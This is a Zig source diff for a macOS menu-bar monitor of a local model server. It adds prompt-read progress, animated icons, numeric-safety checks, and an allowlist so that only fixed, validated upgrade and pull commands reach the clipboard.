@@ -4,8 +4,28 @@ const std = @import("std");
 const builtin = @import("builtin");
 
 const default_port_mod = @import("../default_port.zig");
-const json_text = @import("../json_text.zig");
+const download_progress = @import("../download_progress.zig");
+const json_text = @import("../text/json_text.zig");
 pub const default_port = default_port_mod.port;
+
+/// Fixed-capacity UTF-8 string that truncates cleanly on a character boundary so `objc.nsText` never receives
+/// invalid UTF-8 and returns `nil`.
+pub fn FixedStr(comptime N: usize) type {
+    return struct {
+        buf: [N]u8 = undefined,
+        len: usize = 0,
+
+        pub fn set(self: *@This(), s: []const u8) void {
+            self.len = @min(s.len, N);
+            while (self.len < s.len and self.len > 0 and (s[self.len] & 0xC0) == 0x80) self.len -= 1;
+            @memcpy(self.buf[0..self.len], s[0..self.len]);
+        }
+
+        pub fn get(self: *const @This()) []const u8 {
+            return self.buf[0..self.len];
+        }
+    };
+}
 
 pub const Reason = enum { unknown_argument, missing_value, bad_port };
 pub const Command = union(enum) {
@@ -68,11 +88,59 @@ pub const Link = enum {
 
 pub const Row = struct { request_id: u64, generated: u64 };
 
+/// A request's prompt read, as `/metrics.json` reports it while the request's phase is `prefill`: prompt tokens in
+/// all, those the prefix cache restored, those read so far (the restored included) and the ms spent reading.
+pub const Prefill = struct { total: u64 = 0, cache: u64 = 0, processed: u64 = 0, time_ms: u64 = 0 };
+
+/// What the menu bar shows of a prompt read: the share of its work measured, `(processed - cache) / (total - cache)`,
+/// as a fraction for the fish and as a whole percent (floored) for the readout. A prompt wholly restored is 100.
+pub const Read = struct { fraction: f32, percent: u8 };
+
+pub fn readOf(p: Prefill) Read {
+    const work = p.total -| p.cache;
+    if (work == 0) return if (p.total == 0) .{ .fraction = 0, .percent = 0 } else .{ .fraction = 1, .percent = 100 };
+    const done = @min(p.processed, p.total) -| p.cache;
+    return .{
+        .fraction = @floatCast(@as(f64, @floatFromInt(done)) / @as(f64, @floatFromInt(work))),
+        .percent = @intCast(@as(u128, done) * 100 / work),
+    };
+}
+
+/// A row's `prefill` object, read field by field: a read only where each number is whole and not negative (a
+/// fractional millisecond count is floored), so a value the client cannot use costs it the read, never the answer.
+fn prefillOf(v: std.json.Value) ?Prefill {
+    const obj = switch (v) {
+        .object => |o| o,
+        else => return null,
+    };
+    var out: Prefill = .{};
+    inline for (.{ "total", "cache", "processed", "time_ms" }) |name| {
+        if (obj.get(name)) |n| @field(out, name) = switch (n) {
+            .integer => |i| std.math.cast(u64, i) orelse return null,
+            .float => |f| if (!(f >= 0) or f >= 0x1p64) return null else @intFromFloat(@floor(f)),
+            else => return null,
+        };
+    }
+    return out;
+}
+
+fn tokensLeft(p: Prefill) u64 {
+    return p.total - @min(p.processed, p.total);
+}
+
+/// A read under way shows before one still queued (no chunk timed yet), then the one with the most left.
+fn showsBefore(a: Prefill, b: Prefill) bool {
+    if ((a.time_ms > 0) != (b.time_ms > 0)) return a.time_ms > 0;
+    return tokensLeft(a) > tokensLeft(b);
+}
+
 /// One `/metrics.json?since=` answer, reduced to what the title needs.
 pub const Sample = struct {
     link: Link = .offline,
     decoding: []const Row = &.{},
     prefilling: bool = false,
+    /// The prompt read with the most tokens left, where the server reports reads.
+    read: ?Read = null,
     /// The newest finished request that generated tokens: `generated_tokens / decode_seconds`.
     finished_tps: ?f64 = null,
     /// The newest finished request's prompt speed: `prompt_tokens / prefill_seconds` (`prompt_tokens` excludes the restored).
@@ -94,7 +162,7 @@ const Wire = struct {
         gpu_clock_mhz: u64 = 0,
         gpu_utilization_pct: u64 = 0,
     } = .{},
-    sessions: []const struct { request_id: u64 = 0, phase: []const u8 = "", generated_tokens: u64 = 0 } = &.{},
+    sessions: []const struct { request_id: u64 = 0, phase: []const u8 = "", generated_tokens: u64 = 0, prefill: ?std.json.Value = null } = &.{},
     requests: []const struct {
         t_ms: i64 = 0,
         prompt_tokens: u64 = 0,
@@ -106,6 +174,11 @@ const Wire = struct {
     } = &.{},
     history: ?struct { fields: []const []const u8 = &.{}, samples: []const []const f64 = &.{} } = null,
 };
+
+/// The sample of an answer `parseMetrics` cannot read: the server answers, with nothing of it shown.
+pub fn unreadable(link: Link) Sample {
+    return .{ .link = link };
+}
 
 fn nonZero(v: u64) ?u64 {
     return if (v == 0) null else v;
@@ -121,9 +194,19 @@ pub fn parseMetrics(arena: std.mem.Allocator, body: []const u8) !Sample {
         .gpu_pct = if (wire.gauges.gpu_clock_mhz > 0 or wire.gauges.gpu_utilization_pct > 0) wire.gauges.gpu_utilization_pct else null,
     };
     var rows: std.ArrayList(Row) = .empty;
+    var longest: ?Prefill = null;
     for (wire.sessions) |s| {
         if (std.mem.eql(u8, s.phase, "decode")) try rows.append(arena, .{ .request_id = s.request_id, .generated = s.generated_tokens });
-        if (std.mem.eql(u8, s.phase, "prefill")) out.prefilling = true;
+        if (!std.mem.eql(u8, s.phase, "prefill")) continue;
+        out.prefilling = true;
+        const p = prefillOf(s.prefill orelse continue) orelse continue;
+        if (p.total == 0) continue;
+        if (longest == null or showsBefore(p, longest.?)) {
+            longest = p;
+        }
+    }
+    if (longest) |p| {
+        out.read = readOf(p);
     }
     out.decoding = rows.items;
     var newest_speed_ms: i64 = std.math.minInt(i64);
@@ -133,12 +216,17 @@ pub fn parseMetrics(arena: std.mem.Allocator, body: []const u8) !Sample {
         // `prompt_tokens` already excludes the restored ones; a mostly restored prompt says little about speed.
         const computed = r.prompt_tokens;
         if (std.mem.eql(u8, r.outcome, "ok") and r.t_ms >= newest_prefill_ms and computed > 0 and r.cached_tokens <= computed and r.prefill_seconds > 0) {
-            newest_prefill_ms = r.t_ms;
-            out.finished_prefill_tps = @as(f64, @floatFromInt(computed)) / r.prefill_seconds;
+            const tps = @as(f64, @floatFromInt(computed)) / r.prefill_seconds;
+            if (std.math.isFinite(tps)) {
+                newest_prefill_ms = r.t_ms;
+                out.finished_prefill_tps = tps;
+            }
         }
         if (r.generated_tokens == 0 or r.decode_seconds <= 0 or r.t_ms < newest_speed_ms) continue;
+        const tps = @as(f64, @floatFromInt(r.generated_tokens)) / r.decode_seconds;
+        if (!std.math.isFinite(tps)) continue;
         newest_speed_ms = r.t_ms;
-        out.finished_tps = @as(f64, @floatFromInt(r.generated_tokens)) / r.decode_seconds;
+        out.finished_tps = tps;
     }
     if (wire.history) |h| {
         const ti = fieldIndex(h.fields, "t_ms");
@@ -147,7 +235,11 @@ pub fn parseMetrics(arena: std.mem.Allocator, body: []const u8) !Sample {
             var list: std.ArrayList(Hist) = .empty;
             for (h.samples) |row| {
                 if (row.len <= @max(ti.?, gi.?)) continue;
-                try list.append(arena, .{ .t_ms = @intFromFloat(row[ti.?]), .gen = @intFromFloat(@max(0, row[gi.?])) });
+                const t = row[ti.?];
+                const g = row[gi.?];
+                // Skip non-finite or out-of-range floats so @intFromFloat never triggers UB.
+                if (!(t >= -0x1p63 and t < 0x1p63) or !std.math.isFinite(g) or g >= 0x1p64) continue;
+                try list.append(arena, .{ .t_ms = @intFromFloat(t), .gen = @intFromFloat(@max(0.0, g)) });
             }
             out.hist = list.items;
         }
@@ -160,8 +252,24 @@ fn fieldIndex(fields: []const []const u8, name: []const u8) ?usize {
     return null;
 }
 
+pub const max_pack_repo = 128;
+pub const max_pack_command = "sushi pull ".len + max_pack_repo;
+
+/// Strict validation of a pack's `beamster/<repo>` identifier shared with `cli` and `download_progress`.
+pub fn validPackRepo(repo: []const u8) bool {
+    return repo.len <= max_pack_repo and download_progress.validRepo(download_progress.default_org, repo);
+}
+
+/// Builds the hardcoded `"sushi pull <repo>"` command from a strictly validated `beamster/<repo>` string.
+/// Returns null for any unvalidated, empty, oversized, or malicious repo so nothing unsafe reaches the clipboard.
+pub fn formatPackPullCommand(buf: []u8, repo: []const u8) ?[]const u8 {
+    if (!validPackRepo(repo)) return null;
+    return std.fmt.bufPrint(buf, "sushi pull {s}", .{repo}) catch null;
+}
+
 /// `meta.pack_update` of a `/v1/models` row: a newer pack revision is published.
-pub const PackUpdate = struct { current: []const u8 = "", latest: []const u8 = "", command: []const u8 = "" };
+/// Any server-supplied `command` field is ignored; `sushibar` constructs `"sushi pull <repo>"` from validated `repo`.
+pub const PackUpdate = struct { current: []const u8 = "", latest: []const u8 = "", repo: []const u8 = "" };
 
 pub const ModelState = struct { ready: ?[]const u8 = null, loading: ?[]const u8 = null, pack_update: ?PackUpdate = null };
 
@@ -177,7 +285,7 @@ pub fn parseModelState(arena: std.mem.Allocator, body: []const u8) !ModelState {
     for (list.data) |m| {
         if (out.ready == null and std.mem.eql(u8, m.state, "ready")) {
             out.ready = m.id;
-            if (m.meta.pack_update) |u| if (u.latest.len > 0 and u.command.len > 0) {
+            if (m.meta.pack_update) |u| if (u.latest.len > 0 and validPackRepo(u.repo)) {
                 out.pack_update = u;
             };
         }
@@ -198,6 +306,7 @@ pub const View = struct {
     link: Link,
     decoding: bool = false,
     prefilling: bool = false,
+    read: ?Read = null,
     live: ?f64 = null,
     last: ?f64 = null,
     update_waiting: bool = false,
@@ -212,23 +321,25 @@ pub const Tracker = struct {
     since_ms: i64 = 0,
     decoding: bool = false,
     prefilling: bool = false,
+    read: ?Read = null,
     live: ?f64 = null,
     last: ?f64 = null,
     last_prefill: ?f64 = null,
-
     /// `now_ms` is read before the request went out, so the next `since` cannot skip a request.
     pub fn observe(self: *Tracker, now_ms: i64, sample: Sample) void {
         const prev_live = self.live;
         self.live = null;
         self.decoding = sample.decoding.len > 0;
         self.prefilling = sample.prefilling;
+        self.read = sample.read;
         if (sample.link == .up) {
             self.since_ms = @max(sample.newest_finished_ms, now_ms);
             if (sample.finished_tps) |t| self.last = t;
             if (sample.finished_prefill_tps) |t| self.last_prefill = t;
             const dt_ms = now_ms - self.prev_ms;
             // A poll woken just after the last one spans too few steps to read a speed: keep it and the baseline.
-            if (self.decoding and self.prev_n > 0 and dt_ms < poll_fast_ms / 2) {
+            // A negative dt (backward clock jump) must fall through to re-anchor prev_ms instead of freezing live.
+            if (self.decoding and self.prev_n > 0 and dt_ms >= 0 and dt_ms < poll_fast_ms / 2) {
                 self.live = prev_live;
                 return;
             }
@@ -236,9 +347,12 @@ pub const Tracker = struct {
                 var added: u64 = 0;
                 var matched = false;
                 for (sample.decoding) |row| for (self.prev[0..self.prev_n]) |p| {
-                    if (p.request_id != row.request_id or row.generated < p.generated) continue;
-                    added += row.generated - p.generated;
-                    matched = true;
+                    if (p.request_id != row.request_id) continue;
+                    if (row.generated >= p.generated) {
+                        added +|= row.generated - p.generated;
+                        matched = true;
+                    }
+                    break;
                 };
                 if (matched) self.live = @as(f64, @floatFromInt(added)) * 1000.0 / @as(f64, @floatFromInt(dt_ms));
             }
@@ -248,11 +362,13 @@ pub const Tracker = struct {
         self.prev_ms = now_ms;
     }
 
+    /// The view: the shown read is the last report's, never moved on between reports.
     pub fn view(self: *const Tracker, link: Link) View {
         return .{
             .link = link,
             .decoding = self.decoding,
             .prefilling = self.prefilling,
+            .read = self.read,
             .live = self.live,
             .last = self.last,
         };
@@ -267,33 +383,120 @@ fn speedText(buf: []u8, tps: f64) []const u8 {
         std.fmt.bufPrint(buf, "{d:.1}", .{tps})) catch "?";
 }
 
-/// The menu bar title; a dot follows it while an update waits.
-pub fn title(buf: []u8, v: View) []const u8 {
-    const base = titleBase(buf, v);
-    if (!v.update_waiting) return base;
-    const tail = std.fmt.bufPrint(buf[base.len..], "{s}•", .{if (base.len == 0) "" else " "}) catch return base;
-    return buf[0 .. base.len + tail.len];
+/// The menu bar's stacked readout beside the icon: `READ` over a prompt read's percentage (an ellipsis until the
+/// first report), else `TOK/S` over the live speed; each line at most
+/// `readout_max` characters. Otherwise the icon stands alone.
+pub const Readout = struct { caption: []const u8, value: []const u8 };
+pub const readout_max = 6;
+/// No readout: the icon alone.
+pub const readout_none: Readout = .{ .caption = "", .value = "" };
+/// READ's value until the server has reported the read.
+pub const readout_pending = "\u{2026}";
+
+pub fn readout(buf: *[2 * readout_max + 8]u8, v: View) Readout {
+    if (v.link != .up) return readout_none;
+    if (v.read != null or v.prefilling) {
+        const r = v.read orelse return .{ .caption = "READ", .value = readout_pending };
+        return .{ .caption = "READ", .value = std.fmt.bufPrint(buf, "{d}%", .{r.percent}) catch readout_pending };
+    }
+    if (v.decoding) if (v.live) |t| return .{ .caption = "TOK/S", .value = speedText(buf, t) };
+    return readout_none;
 }
 
-fn titleBase(buf: []u8, v: View) []const u8 {
-    var num: [32]u8 = undefined;
-    const text = switch (v.link) {
-        .offline, .unauthorized, .metrics_off, .silent => std.fmt.bufPrint(buf, "", .{}),
-        .up => if (v.decoding)
-            (if (v.live) |t| std.fmt.bufPrint(buf, "{s} tok/s", .{speedText(&num, t)}) else std.fmt.bufPrint(buf, "generating…", .{}))
-        else if (v.prefilling)
-            std.fmt.bufPrint(buf, "prompt…", .{})
-        else
-            std.fmt.bufPrint(buf, "", .{}),
-    };
-    return text catch "";
+/// The menu bar icon: the outline template while no server answers; once one does, the colour box with its slot lit
+/// green and a grey striped fish (no model), a fish filling orange from its lower left (a model loading) or the whole
+/// sushi (a model ready).
+pub const Icon = enum { outline, empty, loading, ready };
+
+/// The loading icon's animation: its orange sweeps toward the top right and back while the slot blinks.
+pub const loading_frames = 12;
+pub const loading_frame_s: f64 = 0.1;
+
+/// Where a frame's orange gives way to white, as the gradient's two stops, and whether its slot is lit.
+pub const LoadingFrame = struct { orange_at: f32, white_at: f32, lit: bool };
+
+pub fn loadingFrame(i: usize) LoadingFrame {
+    const half = loading_frames / 2;
+    const k = i % loading_frames;
+    const t = @as(f32, @floatFromInt(if (k <= half) k else loading_frames - k)) / half;
+    return .{ .orange_at = 0.05 + 0.4 * t, .white_at = 0.60 + 0.4 * t, .lit = (k / 3) % 2 == 0 };
 }
 
-pub const Icon = enum { outline, color };
+const loading_stops = "<stop offset=\"0.05\" stop-color=\"#ff7a3a\"/><stop offset=\"0.60\" stop-color=\"#fff\"/>";
+const slot_lit = "fill=\"#39ff6a\"";
+const slot_dim = "fill=\"#1c6b30\"";
 
-/// The outline template while no server answers; the colour sushi once one does, whatever it says.
-pub fn iconFor(link: Link) Icon {
-    return if (link == .offline or link == .silent) .outline else .color;
+/// Frame `i` of the loading icon, from the static icon (frame 0) with its gradient stops and slot colour replaced.
+pub fn loadingSvg(buf: []u8, svg: []const u8, i: usize) ![]const u8 {
+    const stops = std.mem.indexOf(u8, svg, loading_stops) orelse return error.LoadingIconChanged;
+    const slot = std.mem.indexOfPos(u8, svg, stops, slot_lit) orelse return error.LoadingIconChanged;
+    const f = loadingFrame(i);
+    var w: std.Io.Writer = .fixed(buf);
+    try w.writeAll(svg[0..stops]);
+    try w.print("<stop offset=\"{d:.2}\" stop-color=\"#ff7a3a\"/><stop offset=\"{d:.2}\" stop-color=\"#fff\"/>", .{ f.orange_at, f.white_at });
+    try w.writeAll(svg[stops + loading_stops.len .. slot]);
+    try w.writeAll(if (f.lit) slot_lit else slot_dim);
+    try w.writeAll(svg[slot + slot_lit.len ..]);
+    return w.buffered();
+}
+
+/// The generating icon: the ready sushi with its slot blinking, lit then dim, `generating_blink_s` each.
+pub const generating_blink_s: f64 = 0.5;
+
+pub fn generatingSvg(buf: []u8, svg: []const u8, lit: bool) ![]const u8 {
+    const slot = std.mem.indexOf(u8, svg, slot_lit) orelse return error.ReadyIconChanged;
+    var w: std.Io.Writer = .fixed(buf);
+    try w.writeAll(svg[0..slot]);
+    try w.writeAll(if (lit) slot_lit else slot_dim);
+    try w.writeAll(svg[slot + slot_lit.len ..]);
+    return w.buffered();
+}
+
+/// The reading icon: the ready sushi whose fish fills with green, left to right, as a prompt is read. A fraction maps
+/// to the step read so far, so the fill never runs ahead of the server's count.
+pub const reading_steps = 50;
+
+pub fn readingStep(fraction: f32) usize {
+    const f = std.math.clamp(fraction, 0, 1);
+    return @intFromFloat(@floor(f * reading_steps));
+}
+
+/// Where step `i`'s green ends, as a fraction of the fish's width.
+pub fn readingEdge(i: usize) f32 {
+    return @as(f32, @floatFromInt(@min(i, reading_steps))) / reading_steps;
+}
+
+const fish_gradient_start = "<linearGradient id=\"fish\"";
+const fish_fill = "fill=\"url(#fish)\" stroke=\"#b03f14\"";
+const fish_stripes_start = "<path d=\"M6.8 4.2";
+
+/// Step `i` of the reading icon, from the ready icon: the fish's gradient becomes a lit green up to the step's edge
+/// (deep at the tail, brightest at the edge, like an LED bar) and pale beyond it, its outline green, its stripes gone.
+pub fn readingSvg(buf: []u8, svg: []const u8, i: usize) ![]const u8 {
+    const grad = std.mem.indexOf(u8, svg, fish_gradient_start) orelse return error.ReadingIconChanged;
+    const grad_end = (std.mem.indexOfPos(u8, svg, grad, "</linearGradient>") orelse return error.ReadingIconChanged) + "</linearGradient>".len;
+    const fill = std.mem.indexOfPos(u8, svg, grad_end, fish_fill) orelse return error.ReadingIconChanged;
+    const stripes = std.mem.indexOfPos(u8, svg, fill, fish_stripes_start) orelse return error.ReadingIconChanged;
+    const stripes_end = (std.mem.indexOfPos(u8, svg, stripes, "/>") orelse return error.ReadingIconChanged) + 2;
+    const at = readingEdge(i);
+    var w: std.Io.Writer = .fixed(buf);
+    try w.writeAll(svg[0..grad]);
+    try w.print("<linearGradient id=\"read\" x1=\"0\" y1=\"0\" x2=\"1\" y2=\"0\"><stop offset=\"0\" stop-color=\"#0fa83a\"/>" ++
+        "<stop offset=\"{d:.3}\" stop-color=\"#6bff96\"/><stop offset=\"{d:.3}\" stop-color=\"#f2f4f6\"/>" ++
+        "<stop offset=\"1\" stop-color=\"#d9dde2\"/></linearGradient>", .{ at, at });
+    try w.writeAll(svg[grad_end..fill]);
+    try w.writeAll("fill=\"url(#read)\" stroke=\"#0b7a2e\"");
+    try w.writeAll(svg[fill + fish_fill.len .. stripes]);
+    try w.writeAll(svg[stripes_end..]);
+    return w.buffered();
+}
+
+/// What `/v1/models` says of the watched server's model, as the header card reads it.
+pub const ModelSeen = struct { ready: bool = false, loading: bool = false };
+
+pub fn iconFor(link: Link, model: ModelSeen) Icon {
+    if (!answering(link)) return .outline;
+    return if (model.ready) .ready else if (model.loading) .loading else .empty;
 }
 
 /// A server replied, whatever it said.
@@ -462,11 +665,43 @@ pub fn fitNote(buf: []u8, text: []const u8, max: usize) []const u8 {
         return buf[0..text.len];
     }
     const ellipsis = "…";
-    var n = if (cap >= ellipsis.len) cap - ellipsis.len else 0;
+    if (cap < ellipsis.len) {
+        var n = cap;
+        while (n > 0 and (text[n] & 0xC0) == 0x80) n -= 1;
+        @memcpy(buf[0..n], text[0..n]);
+        return buf[0..n];
+    }
+    var n = cap - ellipsis.len;
     while (n > 0 and (text[n] & 0xC0) == 0x80) n -= 1;
     @memcpy(buf[0..n], text[0..n]);
     @memcpy(buf[n..][0..ellipsis.len], ellipsis);
     return buf[0 .. n + ellipsis.len];
+}
+
+pub const brew_upgrade_command = "brew upgrade sushi";
+pub const cli_upgrade_command = "sushi update";
+
+/// The fixed set of release-upgrade commands `sushibar` will ever show or copy to the clipboard.
+pub const UpgradeCommand = enum {
+    none,
+    brew,
+    cli,
+
+    pub fn text(self: UpgradeCommand) ?[]const u8 {
+        return switch (self) {
+            .none => null,
+            .brew => brew_upgrade_command,
+            .cli => cli_upgrade_command,
+        };
+    }
+};
+
+/// Maps a server-supplied `/props.update.command` onto the hardcoded allowlist; anything else is `.none`.
+pub fn safeUpgradeCommand(raw: ?[]const u8) UpgradeCommand {
+    const cmd = raw orelse return .none;
+    if (std.mem.eql(u8, cmd, brew_upgrade_command)) return .brew;
+    if (std.mem.eql(u8, cmd, cli_upgrade_command)) return .cli;
+    return .none;
 }
 
 /// The `update` object of `/props`.
@@ -492,7 +727,14 @@ pub fn parseProps(arena: std.mem.Allocator, body: []const u8) !?PropsUpdate {
     };
     const w = try std.json.parseFromSliceLeaky(PropsWire, arena, body, .{ .ignore_unknown_fields = true });
     const u = w.update orelse return null;
-    return .{ .current = u.current, .latest = u.latest, .available = u.available, .command = u.command, .err = u.@"error", .url = u.url };
+    return .{
+        .current = u.current,
+        .latest = u.latest,
+        .available = u.available,
+        .command = safeUpgradeCommand(u.command).text(),
+        .err = u.@"error",
+        .url = u.url,
+    };
 }
 
 pub const releases_url = "https://github.com/beamivalice/sushi/releases/latest";
@@ -632,7 +874,10 @@ pub fn updateState(v: UpdateView) UpdateState {
         .updating => return .updating,
         .none => {},
     }
-    if (v.available and v.path == .brew) return if (v.copied) .copied else .brew_copy;
+    if (v.available and v.path == .brew) {
+        if (safeUpgradeCommand(v.command) == .none) return .idle;
+        return if (v.copied) .copied else .brew_copy;
+    }
     if (v.available and updateEnabled(v)) return .available;
     return switch (v.checked) {
         .up_to_date => .up_to_date,
@@ -653,7 +898,7 @@ pub fn updateButton(buf: []u8, v: UpdateView) UpdateButton {
         .updating => .{ .state = st, .label = "Updating…", .symbol = "arrow.down.circle", .tip = "Updating sushi", .accent = false, .enabled = false, .action = .none, .spinner = true },
         .up_to_date => .{ .state = st, .label = "Up to date", .symbol = "checkmark", .tip = "sushi is up to date", .accent = false, .enabled = false, .action = .none },
         .failed => .{ .state = st, .label = "Retry", .symbol = check_symbol, .tip = "The check failed: click to try again", .accent = false, .enabled = true, .action = .check },
-        .brew_copy => .{ .state = st, .label = "Upgrade", .symbol = "doc.on.doc", .tip = copyLabel(buf, v.command), .accent = true, .enabled = true, .action = .copy_command },
+        .brew_copy => .{ .state = st, .label = "Upgrade", .symbol = "doc.on.doc", .tip = copyLabel(buf, safeUpgradeCommand(v.command).text().?), .accent = true, .enabled = true, .action = .copy_command },
         .copied => .{ .state = st, .label = "Copied", .symbol = "checkmark", .tip = "Paste it in a terminal to upgrade", .accent = false, .enabled = true, .action = .copy_command },
         .available => .{ .state = st, .label = "Update", .symbol = "arrow.down.circle", .tip = updateLabel(buf, v) orelse "Update", .accent = true, .enabled = true, .action = .update, .closes_menu = updateNeedsConfirm(v) },
         .idle => .{ .state = st, .label = "Check", .symbol = check_symbol, .tip = "Check for Updates", .accent = false, .enabled = true, .action = .check },
@@ -1006,7 +1251,13 @@ pub fn buildHeader(a: std.mem.Allocator, in: HeaderIn) !Header {
         .value = if (speed) |t| try a.dupe(u8, speedText(&tmp, t)) else dash,
         .label = if (!in.decoding and in.last != null) "LAST GEN TOK/S" else "GEN TOK/S",
     };
-    h.stats[1] = .{ .value = if (in.last_prefill) |t| try a.dupe(u8, thousands(&tmp, @intFromFloat(@round(t)))) else dash, .label = "PROMPT TOK/S" };
+    h.stats[1] = .{
+        .value = if (in.last_prefill) |t| blk: {
+            const r = @round(t);
+            break :blk if (r >= 0 and r < 0x1p64) try a.dupe(u8, thousands(&tmp, @intFromFloat(r))) else dash;
+        } else dash,
+        .label = "PROMPT TOK/S",
+    };
     const mhz_ok = (in.gpu_mhz orelse 0) > 0;
     h.stats[2] = if (in.gpu_pct) |p| .{
         .value = fmt(a, "{d}%", .{p}),
@@ -1056,16 +1307,17 @@ pub fn sparkCaption(buf: []u8, pts: []const SparkPoint, window_ms: i64) []const 
 const spark_max_dt_ms: i64 = 5000;
 
 pub fn sparkPoints(out: []SparkPoint, hist: []const Hist, now_ms: i64, window_ms: i64) []SparkPoint {
+    if (window_ms <= 0) return out[0..0];
     var n: usize = 0;
-    const start = now_ms - window_ms;
+    const start = now_ms -| window_ms;
     var prev_emitted = false;
     var i: usize = 1;
     while (i < hist.len and n < out.len) : (i += 1) {
         const a = hist[i - 1];
         const b = hist[i];
         if (b.t_ms < start) continue;
-        const dt = b.t_ms - a.t_ms;
-        const x: f32 = @floatCast(@min(1.0, @as(f64, @floatFromInt(b.t_ms - start)) / @as(f64, @floatFromInt(window_ms))));
+        const dt = b.t_ms -| a.t_ms;
+        const x: f32 = @floatCast(@min(1.0, @as(f64, @floatFromInt(b.t_ms -| start)) / @as(f64, @floatFromInt(window_ms))));
         if (b.gen < a.gen or dt <= 0) {
             out[n] = .{ .x = x, .v = 0, .gap = true };
             prev_emitted = true;
@@ -1206,12 +1458,15 @@ pub fn argsServe(args: []const u8, port: u16) bool {
     return serving and port_ok;
 }
 
-/// The value of `--log-file` in a process's arguments.
+/// The value of `--log-file` in a process's arguments; the last one wins, as the server reads them.
 pub fn argsLogFile(args: []const u8) ?[]const u8 {
     var it = ProcArgs.init(args) orelse return null;
     var prev: []const u8 = "";
-    while (it.next()) |a| : (prev = a) if (std.mem.eql(u8, prev, "--log-file")) return a;
-    return null;
+    var out: ?[]const u8 = null;
+    while (it.next()) |a| : (prev = a) if (std.mem.eql(u8, prev, "--log-file")) {
+        out = a;
+    };
+    return out;
 }
 
 /// `name` in the directory of the running executable.
@@ -1219,7 +1474,6 @@ pub fn siblingPath(buf: []u8, exe_path: []const u8, name: []const u8) ?[]const u
     const dir = std.fs.path.dirname(exe_path) orelse return null;
     return std.fmt.bufPrint(buf, "{s}/{s}", .{ dir, name }) catch null;
 }
-
 
 // ── Ports ────────────────────────────────────────────────────────────────
 
@@ -1347,29 +1601,31 @@ pub const Saved = struct {
 /// A file from before added ports holds the one key `port`; one from before the model has no `model`; one from
 /// before the LAN switch has no `lan`.
 pub fn parseSaved(text: []const u8) Saved {
-    var arena: std.heap.FixedBufferAllocator = .init(&saved_scratch);
-    const v = std.json.parseFromSliceLeaky(std.json.Value, arena.allocator(), text, .{}) catch return .{};
-    const obj = switch (v) {
-        .object => |o| o,
-        else => return .{},
+    const WireSaved = struct {
+        port: ?std.json.Value = null,
+        ports: ?std.json.Value = null,
+        model: ?std.json.Value = null,
+        lan: ?std.json.Value = null,
     };
+    var scratch: [saved_max_bytes * 2]u8 = undefined;
+    var arena: std.heap.FixedBufferAllocator = .init(&scratch);
+    const doc = std.json.parseFromSliceLeaky(WireSaved, arena.allocator(), text, .{ .ignore_unknown_fields = true }) catch return .{};
     var out: Saved = .{};
-    if (obj.get("port")) |p| out.port = default_port_mod.fromValue(p);
-    if (obj.get("ports")) |list| if (list == .array) for (list.array.items) |item| {
+    if (doc.port) |p| out.port = default_port_mod.fromValue(p);
+    if (doc.ports) |list| if (list == .array) for (list.array.items) |item| {
         const p = default_port_mod.fromValue(item) orelse continue;
         out.ports.add(p, 0);
     };
-    if (obj.get("model")) |m| if (m == .string and m.string.len <= max_model) {
+    if (doc.model) |m| if (m == .string and m.string.len <= max_model) {
         @memcpy(out.model_buf[0..m.string.len], m.string);
         out.model_len = m.string.len;
     };
-    if (obj.get("lan")) |l| if (l == .bool) {
+    if (doc.lan) |l| if (l == .bool) {
         out.lan = l.bool;
     };
     return out;
 }
 pub const saved_max_bytes = 8192;
-var saved_scratch: [saved_max_bytes]u8 = undefined;
 
 pub fn formatSaved(buf: []u8, watched: u16, ports: []const u16, model: []const u8, lan: bool) []const u8 {
     var w: std.Io.Writer = .fixed(buf);
@@ -1421,13 +1677,10 @@ pub fn unloadModelBody(buf: []u8, model: []const u8) []const u8 {
 /// The port the Port menu lists first and never lets go: `server.port` of `model-settings.json`, else the built-in
 /// one. The same rule as the server's, through `default_port.fromValue`.
 pub fn defaultPortOf(arena: std.mem.Allocator, settings_json: []const u8) u16 {
-    const v = std.json.parseFromSliceLeaky(std.json.Value, arena, settings_json, .{}) catch return default_port;
-    const server = switch (v) {
-        .object => |o| o.get("server") orelse return default_port,
-        else => return default_port,
-    };
-    if (server != .object) return default_port;
-    return default_port_mod.fromValue(server.object.get("port") orelse return default_port) orelse default_port;
+    const Doc = struct { server: ?struct { port: ?std.json.Value = null } = null };
+    const doc = std.json.parseFromSliceLeaky(Doc, arena, settings_json, .{ .ignore_unknown_fields = true }) catch return default_port;
+    const server = doc.server orelse return default_port;
+    return default_port_mod.fromValue(server.port orelse return default_port) orelse default_port;
 }
 
 /// Where the watch goes when `removed` is forgotten: the default port if it was the watched one.
@@ -1450,8 +1703,8 @@ pub fn noteKept(problem: bool, at_ms: i64, open_ms: i64) bool {
     return problem or open_ms - at_ms < note_kept_ms;
 }
 
-/// Who owns a note: the update flow, a server that went away or did not start, or anything else.
-pub const NoteKind = enum { update, server, other };
+/// Who owns a note: the update flow, a server that went away or did not start, a failed model load/unload, or anything else.
+pub const NoteKind = enum { update, server, model_load, model_unload, other };
 
 /// A finished update check replaces the notes about updates and no other: a crash note stays.
 pub fn checkReplacesNote(kind: NoteKind) bool {
@@ -1461,6 +1714,24 @@ pub fn checkReplacesNote(kind: NoteKind) bool {
 /// A server-kind note on `note_port` goes when a server answers there again.
 pub fn recoveryClearsNote(kind: NoteKind, note_port: u16, recovered_port: u16) bool {
     return kind == .server and recovered_port != 0 and note_port == recovered_port;
+}
+
+/// A failed model-load note on `note_port` clears once that port is loading, has a model loaded, or went offline;
+/// a failed unload note clears once that port answers with no model loaded (and is not loading) or went offline.
+pub fn modelStateClearsNote(kind: NoteKind, note_port: u16, port: u16, link: Link, loading: bool, has_model: bool) bool {
+    if (note_port == 0 or note_port != port) return false;
+    const authed = link == .up or link == .metrics_off;
+    return switch (kind) {
+        .model_load => link == .offline or (authed and (loading or has_model)),
+        .model_unload => link == .offline or (authed and !loading and !has_model),
+        .update, .server, .other => false,
+    };
+}
+
+/// Starting or completing a model operation on `op_port` clears any prior model load/unload error on that port.
+pub fn modelOpClearsNote(kind: NoteKind, note_port: u16, op_port: u16) bool {
+    if (note_port == 0 or note_port != op_port) return false;
+    return kind == .model_load or kind == .model_unload;
 }
 
 /// The longest a note is drawn in the menu; the item's tooltip has the rest, so the menu keeps its width.
@@ -1630,6 +1901,95 @@ pub fn atBottom(visible_max_y: f64, doc_height: f64) bool {
     return visible_max_y >= doc_height - 24;
 }
 
+// ── Multi-monitor display placement ──────────────────────────────────────
+
+/// Where `sushibar` draws in the menu bar: a standard `NSStatusItem` when only one monitor carries a menu bar, or
+/// a status-level panel pinned exclusively to the primary monitor when multiple monitors have separate menu bars.
+pub const BarMode = enum { status_item, main_window };
+
